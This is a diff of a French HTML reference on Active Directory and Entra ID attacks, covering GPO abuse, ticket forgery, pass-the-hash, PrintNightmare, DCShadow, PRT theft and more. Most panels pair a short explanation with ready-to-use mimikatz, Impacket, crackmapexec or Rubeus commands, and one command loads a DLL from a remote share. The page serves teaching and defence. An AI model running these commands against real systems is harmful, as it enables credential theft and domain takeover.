-    <article class="ad-panneau" role="tabpanel" id="ad-p-gpo-abuse" aria-labelledby="ad-t-gpo-abuse" data-panneau="gpo-abuse">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-gpo-abuse" aria-label="GPO détournée" data-panneau="gpo-abuse">
       <h2>GPO détournée</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Un droit d&rsquo;écriture sur une GPO — sur son objet dans l&rsquo;annuaire ou sur ses fichiers dans SYSVOL — permet d&rsquo;y ajouter une tâche planifiée immédiate. À la prochaine actualisation de stratégie, toutes les machines liées l&rsquo;exécutent, en SYSTEM.</div>
@@ -1541,7 +1372,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>SharpGPOAbuse --AddComputerTask --TaskName t --Author ADMIN --Command cmd.exe --Arguments /c payload --GPOName GPO-VULN</code></div>
       <div class="ad-point"><code>pyGPOAbuse.py --addcomputertask --taskname t --cmd payload --gpo GPO-VULN</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-extrasid" aria-labelledby="ad-t-extrasid" data-panneau="extrasid">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-extrasid" aria-label="ExtraSID (enfant vers parent)" data-panneau="extrasid">
       <h2>ExtraSID (enfant vers parent)</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Compromettre un domaine enfant ne suffit pas en théorie… sauf si le filtre de SID ne s&rsquo;applique pas entre enfant et parent. On forge alors un TGT d&rsquo;enfant portant dans son SID History le SID d&rsquo;un groupe du parent : administrateur de la forêt.</div>
@@ -1562,7 +1393,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point">mimikatz <code>kerberos::golden /domain:enfant.lab /sid:S-1-5-21-… /sids:S-1-5-21-&lt;parent&gt;-512 /rc4:&lt;hash&gt; /user:utilisateur /ptt</code></div>
       <div class="ad-point">Impacket <code>raisechild.py</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-trust-ticket" aria-labelledby="ad-t-trust-ticket" data-panneau="trust-ticket">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-trust-ticket" aria-label="Trust Ticket" data-panneau="trust-ticket">
       <h2>Trust Ticket</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Une confiance entre deux domaines repose sur un compte partagé (comme <code>ENFANT$</code>) dont la clé est connue des deux côtés. Avec ce hash, on forge un TGT inter-domaine et on demande des tickets dans l&rsquo;autre domaine pour n&rsquo;importe qui.</div>
@@ -1582,7 +1413,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point">mimikatz <code>kerberos::golden /domain:enfant.lab /target:parent.lab /rc4:&lt;hash&gt; /user:utilisateur /service:krbtgt /sid:S-1-5-21-… /sids:…</code></div>
       <div class="ad-point">Rubeus <code>asktgs</code> avec le TGT inter-domaine forgé.</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-proxylogon" aria-labelledby="ad-t-proxylogon" data-panneau="proxylogon">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-proxylogon" aria-label="ProxyLogon" data-panneau="proxylogon">
       <h2>ProxyLogon</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Une faille SSRF dans Exchange (CVE-2021-26855) permet au serveur de faire des requêtes HTTP vers lui-même, en tant que serveur. On lit la boîte de l&rsquo;administrateur, puis on pose un shell web. Exchange est Tier 0 par défaut : le domaine suit.</div>
@@ -1601,7 +1432,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <h3>Outils</h3>
       <div class="ad-point">PoC publics multiples depuis mars 2021 — citer des PoC vérifiés uniquement ; fiche de compréhension.</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-proxyshell" aria-labelledby="ad-t-proxyshell" data-panneau="proxyshell">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-proxyshell" aria-label="ProxyShell" data-panneau="proxyshell">
       <h2>ProxyShell</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Trois failles enchaînées (CVE-2021-34473, 34523, 31207) : contournement de la liste d&rsquo;accès via une confusion d&rsquo;URL, exécution PowerShell en tant que SYSTEM, puis export d&rsquo;un message vers le répertoire web pour en faire un shell.</div>
@@ -1620,7 +1451,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <h3>Outils</h3>
       <div class="ad-point">PoC publics depuis juillet 2021 — fiche de compréhension.</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-sccm-pxe" aria-labelledby="ad-t-sccm-pxe" data-panneau="sccm-pxe">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-sccm-pxe" aria-label="PXE : secrets dans les images" data-panneau="sccm-pxe">
       <h2>PXE : secrets dans les images</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Un serveur SCCM avec rôle PXE distribue ses images de démarrage par TFTP, sans authentifier le client. Le fichier de variables chiffré qui accompagne l&rsquo;image contient les comptes du domaine : NAA, comptes de séquence de tâches. Un mot de passe PXE vide, et tout sort en clair.</div>
@@ -1642,7 +1473,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>pxethiefy</code>, <code>SharpPXE</code>, <code>SCCMSecrets.py</code> (Synacktiv)</div>
       <div class="ad-point">Référence de conf : <strong>Misconfiguration-Manager</strong> (CRED-1)</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-sccm-client-push" aria-labelledby="ad-t-sccm-client-push" data-panneau="sccm-client-push">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-sccm-client-push" aria-label="Client push install" data-panneau="sccm-client-push">
       <h2>Client push install</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Quand SCCM installe son agent par « push », le serveur de site s&rsquo;authentifie en NTLM chez la cible. On crée un compte machine et on déclenche le push vers nous : le serveur frappe à notre porte, et le relais mène à la base du site — donc à l&rsquo;admin complet.</div>
@@ -1665,7 +1496,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>sccmhunter</code> pour la reconnaissance et l&rsquo;attaque SCCM</div>
       <div class="ad-point">Référence : SpecterOps, « SCCM Site Takeover » (Chris Thompson, 2023)</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-sccm-naa" aria-labelledby="ad-t-sccm-naa" data-panneau="sccm-naa">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-sccm-naa" aria-label="NAA et secrets de stratégie" data-panneau="sccm-naa">
       <h2>NAA et secrets de stratégie</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Les clients SCCM conservent leur stratégie en local, dans WMI, avec des secrets chiffrés par DPAPI au nom de la machine. Administrateur du poste, on les déchiffre : le compte NAA en sort — souvent administrateur local partout.</div>
@@ -1687,7 +1518,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>SharpDPAPI secrets</code></div>
       <div class="ad-point"><code>sccmwtf</code> (xpn) — extraction NAA</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-sauvegardes-ntds" aria-labelledby="ad-t-sauvegardes-ntds" data-panneau="sauvegardes-ntds">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-sauvegardes-ntds" aria-label="Restaurer la base AD" data-panneau="sauvegardes-ntds">
       <h2>Restaurer la base AD</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Les sauvegardes d&rsquo;un contrôleur de domaine contiennent <code>ntds.dit</code> et la ruche <code>SYSTEM</code>. Depuis un serveur de sauvegarde — ou par la faille de sa console — on les récupère : tous les hashes, sans jamais toucher au DC.</div>
@@ -1708,7 +1539,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point">Console du produit (Veeam, Commvault…), partage du serveur de backup</div>
       <div class="ad-point"><code>impacket-secretsdump -system SYSTEM -ntds ntds.dit LOCAL</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-mssql-liens" aria-labelledby="ad-t-mssql-liens" data-panneau="mssql-liens">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-mssql-liens" aria-label="MSSQL : liens de confiance" data-panneau="mssql-liens">
       <h2>MSSQL : liens de confiance</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Un simple droit d&rsquo;exécuter <code>xp_dirtree</code> sur un serveur SQL suffit à le faire s&rsquo;authentifier chez nous. Et si ce serveur a des liens de confiance vers d&rsquo;autres instances, on rebondit de lien en lien jusqu&rsquo;à <code>xp_cmdshell</code>.</div>
@@ -1728,7 +1559,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>impacket-mssqlclient domaine/utilisateur:motdepasse@</code> — connecteur MSSQL d&rsquo;Impacket</div>
       <div class="ad-point">SQLRecon</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-wsus" aria-labelledby="ad-t-wsus" data-panneau="wsus">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-wsus" aria-label="WSUS" data-panneau="wsus">
       <h2>WSUS</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Par défaut, WSUS parle HTTP (port 8530) à ses clients, sans TLS. Un homme du milieu sert un faux correctif : les clients l&rsquo;installent et l&rsquo;exécutent en SYSTEM. WSUS est déprécié depuis 2024, mais le HTTP reste vivant sur les parcs.</div>
@@ -1749,7 +1580,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <h3>Outils</h3>
       <div class="ad-point">PyWSUS (GoSecure), WSUSpect Proxy</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-pass-the-hash" aria-labelledby="ad-t-pass-the-hash" data-panneau="pass-the-hash">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-pass-the-hash" aria-label="Pass-the-Hash" data-panneau="pass-the-hash">
       <h2>Pass-the-Hash</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Avec le hash NTLM d&rsquo;un compte — et sans jamais connaître son mot de passe — on ouvre une session sur une machine. NTLM n&rsquo;utilise jamais le mot de passe en clair : tout repose sur son hash.</div>
@@ -1770,7 +1601,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>crackmapexec smb 10.0.0.10 -u administrateur -H &lt;hash&gt;</code></div>
       <div class="ad-point">mimikatz <code>sekurlsa::pth /user:administrateur /ntlm:&lt;hash&gt;</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-pass-the-ticket" aria-labelledby="ad-t-pass-the-ticket" data-panneau="pass-the-ticket">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-pass-the-ticket" aria-label="Pass-the-Ticket" data-panneau="pass-the-ticket">
       <h2>Pass-the-Ticket</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Un ticket Kerberos exporté d&rsquo;une machine s&rsquo;injecte dans la mémoire d&rsquo;une autre et s&rsquo;utilise tel quel, jusqu&rsquo;à son expiration. Le ticket n&rsquo;est lié ni à la machine ni à une session : seul compte le fait de le présenter.</div>
@@ -1791,7 +1622,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>Rubeus ptt /ticket:ticket.kirbi</code></div>
       <div class="ad-point">Côté Linux : <code>export KRB5CCNAME=ticket.ccache</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-pass-the-certificate" aria-labelledby="ad-t-pass-the-certificate" data-panneau="pass-the-certificate">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-pass-the-certificate" aria-label="Pass-the-Certificate" data-panneau="pass-the-certificate">
       <h2>Pass-the-Certificate</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Un certificat utilisateur avec sa clé privée s&rsquo;utilise comme un identifiant : PKINIT en tire un TGT, et le PAC rend souvent le hash NTLM du compte par la même occasion. Le certificat remplace le mot de passe.</div>
@@ -1808,7 +1639,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>certipy auth -pfx admin.pfx -dc-ip 10.0.0.10</code></div>
       <div class="ad-point">Côté Linux : <code>getnthash.py -key-of-key domaine/administrateur -pfx admin.pfx</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-execution-distante" aria-labelledby="ad-t-execution-distante" data-panneau="execution-distante">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-execution-distante" aria-label="Exécution distante" data-panneau="execution-distante">
       <h2>Exécution distante</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Administrateur d&rsquo;une machine, on peut y exécuter du code de dix façons : service (PsExec), WMI, WinRM, tâche planifiée, DCOM. Elles laissent des traces très différentes — savoir laquelle choisir est une question d&rsquo;opsec.</div>
@@ -1829,7 +1660,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>impacket-wmiexec</code>, <code>impacket-atexec</code>, <code>impacket-dcomexec</code></div>
       <div class="ad-point"><code>crackmapexec winrm srv01.domaine.lab -u administrateur -H &lt;hash&gt; -x whoami</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-potato" aria-labelledby="ad-t-potato" data-panneau="potato">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-potato" aria-label="Potato" data-panneau="potato">
       <h2>Potato</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Avec <code>SeImpersonatePrivilege</code> — typique d&rsquo;un compte de service IIS, SQL ou WinRM — on force un compte plus privilégié, <code>SYSTEM</code>, à s&rsquo;authentifier chez soi. On relaie cette authentification vers un service local, et on ressort avec son jeton.</div>
@@ -1850,7 +1681,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>GodPotato -cmd &quot;cmd /c whoami&quot;</code></div>
       <div class="ad-point"><code>GenericPotato</code>, <code>JuicyPotatoNG</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-privileges" aria-labelledby="ad-t-privileges" data-panneau="privileges">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-privileges" aria-label="Privilèges abusables" data-panneau="privileges">
       <h2>Privilèges abusables</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Certains privilèges Windows valent une escalade à eux seuls : <code>SeBackupPrivilege</code> lit tout, <code>ntds.dit</code> compris, <code>SeDebugPrivilege</code> lit la mémoire de LSASS, <code>SeImpersonatePrivilege</code> mène aux Potato. <code>whoami /priv</code> vaut mieux qu&rsquo;un exploit.</div>
@@ -1871,7 +1702,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point">Référence <strong>Priv2Admin</strong> (hatRiot / token-priv) — tableau des escalades par privilège</div>
       <div class="ad-point"><code>robocopy /B</code> et <code>diskshadow</code> pour SeBackup, <code>GodPotato</code> pour SeImpersonate</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-groupes-integres" aria-labelledby="ad-t-groupes-integres" data-panneau="groupes-integres">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-groupes-integres" aria-label="Groupes intégrés" data-panneau="groupes-integres">
       <h2>Groupes intégrés</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Certains groupes intégrés semblent anodins et ouvrent la porte du domaine : Backup Operators lit la base du DC, Server Operators pilote ses services, Print Operators charge des pilotes. Les vider vaut une chasse aux failles.</div>
@@ -1895,7 +1726,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point">PowerView <code>Get-DomainGroupMember -Identity &quot;Backup Operators&quot; -Recurse</code></div>
       <div class="ad-point"><code>dnscmd dc01.domaine.lab /config /serverlevelplugindll \\hôte\mal.dll</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-printnightmare" aria-labelledby="ad-t-printnightmare" data-panneau="printnightmare">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-printnightmare" aria-label="PrintNightmare" data-panneau="printnightmare">
       <h2>PrintNightmare</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Le service Spooler accepte qu&rsquo;un utilisateur authentifié lui fasse charger un pilote d&rsquo;impression — donc une DLL de notre choix, prise sur un partage. Il la charge en SYSTEM, à distance.</div>
@@ -1915,7 +1746,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <h3>Outils</h3>
       <div class="ad-point">PoC publics multiples depuis juin-juillet 2021 — citer des PoC vérifiés uniquement ; fiche de compréhension.</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-uac-bypass" aria-labelledby="ad-t-uac-bypass" data-panneau="uac-bypass">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-uac-bypass" aria-label="Contournement d&#39;UAC" data-panneau="uac-bypass">
       <h2>Contournement d&#39;UAC</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Sur un poste où notre compte est administrateur local (mode « approbation d&rsquo;admin »), certains outils Windows signés s&rsquo;exécutent élevés sans prompt : <code>fodhelper</code>, <code>computerdefaults</code>. On pose une clé de registre, on les déclenche — et le processus est élevé.</div>
@@ -1935,7 +1766,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point">Répertoire <strong>UACME</strong> — référence des méthodes par version de Windows</div>
       <div class="ad-point">PowerUp (<code>Invoke-AllChecks</code>) signale les pistes locales</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-skeleton-key" aria-labelledby="ad-t-skeleton-key" data-panneau="skeleton-key">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-skeleton-key" aria-label="Skeleton Key" data-panneau="skeleton-key">
       <h2>Skeleton Key</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Une fois administrateur du domaine, on injecte un correctif dans la mémoire de LSASS sur le contrôleur de domaine : tous les comptes acceptent désormais un mot de passe passe-partout, en plus du leur. Rien n&rsquo;est écrit sur le disque.</div>
@@ -1955,7 +1786,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <h3>Outils</h3>
       <div class="ad-point">mimikatz <code>misc::skeleton</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-dcshadow" aria-labelledby="ad-t-dcshadow" data-panneau="dcshadow">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-dcshadow" aria-label="DCShadow" data-panneau="dcshadow">
       <h2>DCShadow</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">On fait temporairement passer une machine contrôlée pour un contrôleur de domaine, et on lui fait « répliquer » vers un vrai DC la modification de notre choix : SID History, SPN, mot de passe. Le journal désigne un DC, pas un attaquant.</div>
@@ -1975,7 +1806,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <h3>Outils</h3>
       <div class="ad-point">mimikatz <code>lsadump::dcshadow</code> — deux instances : l&rsquo;une enregistre, l&rsquo;autre pousse.</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-adminsdholder" aria-labelledby="ad-t-adminsdholder" data-panneau="adminsdholder">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-adminsdholder" aria-label="AdminSDHolder" data-panneau="adminsdholder">
       <h2>AdminSDHolder</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Toutes les heures, le DC réapplique aux comptes et groupes protégés les droits de l&rsquo;objet AdminSDHolder. Un droit ajouté sur cet objet se retrouve donc sur tous les comptes administrateurs — et revient sans cesse, même après nettoyage.</div>
@@ -1995,7 +1826,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <h3>Outils</h3>
       <div class="ad-point">PowerView <code>Add-DomainObjectAcl -TargetIdentity AdminSDHolder -PrincipalIdentity utilisateur -Rights All</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-sid-history" aria-labelledby="ad-t-sid-history" data-panneau="sid-history">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-sid-history" aria-label="SID History" data-panneau="sid-history">
       <h2>SID History</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">L&rsquo;attribut <code>SID History</code> d&rsquo;un compte liste des identifiants d&rsquo;un autre domaine, ajoutés à chaque ticket. Avec les droits suffisants, on y inscrit le SID d&rsquo;un groupe privilégié : le compte accède à tout, sans être membre de rien.</div>
@@ -2016,7 +1847,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>addsid.py</code> (Impacket) — écriture par LDAPS</div>
       <div class="ad-point">mimikatz <code>sid::modify</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-krbtgt-double-reset" aria-labelledby="ad-t-krbtgt-double-reset" data-panneau="krbtgt-double-reset">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-krbtgt-double-reset" aria-label="krbtgt : réinitialiser deux fois" data-panneau="krbtgt-double-reset">
       <h2>krbtgt : réinitialiser deux fois</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Le compte <code>krbtgt</code> a toujours deux mots de passe valides : l&rsquo;actuel et le précédent. Après un vol de sa clé, une seule réinitialisation laisse les Golden Tickets en vie. Il en faut deux, espacées de plus que la durée de vie maximale d&rsquo;un ticket.</div>
@@ -2036,7 +1867,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <h3>Outils</h3>
       <div class="ad-point"><code>Reset-KrbtgtKey.ps1</code> (Microsoft), <code>Get-ADReplicationPartnerMetadata</code> pour vérifier la réplication.</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-adsync" aria-labelledby="ad-t-adsync" data-panneau="adsync">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-adsync" aria-label="Compte de synchronisation" data-panneau="adsync">
       <h2>Compte de synchronisation</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Entra Connect synchronise l&rsquo;annuaire avec Entra ID grâce à un compte qui a des droits des deux côtés. Administrateur du serveur de synchronisation, on extrait ses secrets depuis sa base SQL locale — et le tenant tombe avec eux.</div>
@@ -2054,7 +1885,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>SyncAttack</code> (fox-it) — extraction des secrets de synchro</div>
       <div class="ad-point"><code>AzureADConnectAuthentication</code> (dirkjanm) — connexion avec ces identifiants</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-syncvalence" aria-labelledby="ad-t-syncvalence" data-panneau="syncvalence">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-syncvalence" aria-label="Syncvalence" data-panneau="syncvalence">
       <h2>Syncvalence</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Le mécanisme derrière le nom : compromettre la synchronisation, réécrire les identités, finir administrateur global. Le compte de synchronisation peut écrire les attributs et les mots de passe de n&rsquo;importe quel utilisateur synchronisé — administrateur global compris.</div>
@@ -2072,7 +1903,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>SyncAttack</code> (fox-it)</div>
       <div class="ad-point"><code>AzureADConnectAuthentication</code> (dirkjanm)</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-seamless-sso" aria-labelledby="ad-t-seamless-sso" data-panneau="seamless-sso">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-seamless-sso" aria-label="Seamless SSO" data-panneau="seamless-sso">
       <h2>Seamless SSO</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">La connexion unique d&rsquo;Entra Connect repose sur un ticket Kerberos demandé au KDC de l&rsquo;Active Directory pour le compte AZUREADSSOACC. Avec sa clé AES 256, on forge ce ticket pour n&rsquo;importe quel utilisateur — et on entre dans le tenant sans MFA.</div>
@@ -2095,7 +1926,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>roadtx browser --autologin</code></div>
       <div class="ad-point">AADInternals pour la rotation de la clé</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-cloud-kerberos-trust" aria-labelledby="ad-t-cloud-kerberos-trust" data-panneau="cloud-kerberos-trust">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-cloud-kerberos-trust" aria-label="Cloud Kerberos trust" data-panneau="cloud-kerberos-trust">
       <h2>Cloud Kerberos trust</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Avec la « confiance Kerberos cloud », Entra ID délivre des TGT partiels scellés avec la clé d&rsquo;un objet de l&rsquo;annuaire local : AZUREADKERBEROS. La clé se réplique comme celle de n&rsquo;importe quel compte — et le PAC des TGT partiels suit le SID History.</div>
@@ -2113,7 +1944,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point"><code>roadtx</code> — jetons et TGT partiels côté cloud</div>
       <div class="ad-point">Référence : dirkjanm.io, « Obtaining Domain Admin from Azure AD via Cloud Kerberos Trust »</div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-prt-theft" aria-labelledby="ad-t-prt-theft" data-panneau="prt-theft">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-prt-theft" aria-label="Vol de PRT" data-panneau="prt-theft">
       <h2>Vol de PRT</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Le Primary Refresh Token est le sésame d&rsquo;un appareil inscrit dans Entra ID. Volé avec sa clé de session depuis CloudAP, il sert depuis n&rsquo;importe où — et les jetons obtenus valent une authentification multifacteur.</div>
@@ -2131,7 +1962,7 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point">mimikatz <code>sekurlsa::cloudap</code></div>
       <div class="ad-point"><code>roadtx prt</code>, <code>roadtx importprt</code>, <code>roadtx gettokens</code></div>
     </article>
-    <article class="ad-panneau" role="tabpanel" id="ad-p-adfs-golden" aria-labelledby="ad-t-adfs-golden" data-panneau="adfs-golden">
+    <article class="ad-panneau" role="tabpanel" id="ad-p-adfs-golden" aria-label="Golden Federation" data-panneau="adfs-golden">
       <h2>Golden Federation</h2>
       <p class="ad-panneau__etat">Schéma animé</p>
       <div class="ad-texte">Un serveur ADFS signe les jetons SAML avec son certificat de signature. Avec ce certificat — et la clé DKM qui protège sa clé privée, stockée dans l&rsquo;annuaire — on forge des jetons pour n&rsquo;importe quel utilisateur, pour toujours.</div>
@@ -2152,124 +1983,286 @@ Choisis une famille, puis une attaque. Le lien dans la barre d’adresse (#golde
       <div class="ad-point">Contexte historique : SolarWinds (2020)</div>
     </article>
   </div>
-</section>
 
-<script>
-  (function () {
-    var root = document.querySelector('[data-ad-tabs]');
-    if (!root) return;
-    root.classList.add('ad-js');
-    var onglets = Array.prototype.slice.call(root.querySelectorAll('.ad-onglet'));
-    var barres = Array.prototype.slice.call(root.querySelectorAll('.ad-barre[data-parent]'));
-    var panneaux = Array.prototype.slice.call(root.querySelectorAll('[data-panneau]'));
-    var feuilles = onglets.filter(function (o) { return o.hasAttribute('data-panneau'); });
+  <script data-ad-arbre type="application/json">[{"attaques":[],"nom":"Kerberos","slug":"kerberos","sous":[{"attaques":[{"nom":"Kerberos : qui chiffre quoi","slug":"kerberos-cles"}],"nom":"Fondamentaux","slug":"fondamentaux"},{"attaques":[{"nom":"Kerberoasting","slug":"kerberoasting"},{"nom":"AS-REP Roasting","slug":"as-rep-roasting"}],"nom":"Roasting","slug":"roasting"},{"attaques":[{"nom":"Golden Ticket","slug":"golden-ticket"},{"nom":"Silver Ticket","slug":"silver-ticket"},{"nom":"Diamond Ticket","slug":"diamond-ticket"}],"nom":"Forges de tickets","slug":"forges"},{"attaques":[{"nom":"Overpass-the-Hash (Pass-the-Key)","slug":"overpass-the-hash"}],"nom":"Hash vers ticket","slug":"conversion"}]},{"attaques":[],"nom":"Délégations","slug":"delegations","sous":[{"attaques":[{"nom":"RBCD","slug":"rbcd"},{"nom":"Délégation contrainte classique","slug":"delegation-contrainte"},{"nom":"S4U2Self","slug":"s4u2self"}],"nom":"Délégation contrainte (S4U)","slug":"s4u"},{"attaques":[{"nom":"Délégation non contrainte","slug":"delegation-non-contrainte"}],"nom":"Délégation non contrainte","slug":"non-contrainte"}]},{"attaques":[],"nom":"Certificats (ADCS)","slug":"adcs","sous":[{"attaques":[{"nom":"ESC1","slug":"esc1"},{"nom":"ESC2 \u0026 ESC3","slug":"esc2-esc3"},{"nom":"ESC4","slug":"esc4"},{"nom":"ESC6","slug":"esc6"},{"nom":"ESC15","slug":"esc15"}],"nom":"Modèles de certificat","slug":"modeles"},{"attaques":[{"nom":"ESC8","slug":"esc8"},{"nom":"ESC11","slug":"esc11"}],"nom":"Relais vers la CA","slug":"relais"},{"attaques":[{"nom":"ESC9","slug":"esc9"},{"nom":"ESC10","slug":"esc10"},{"nom":"ESC16","slug":"esc16"}],"nom":"Correspondance de certificats","slug":"mapping"},{"attaques":[{"nom":"Certifried","slug":"certifried"},{"nom":"Shadow 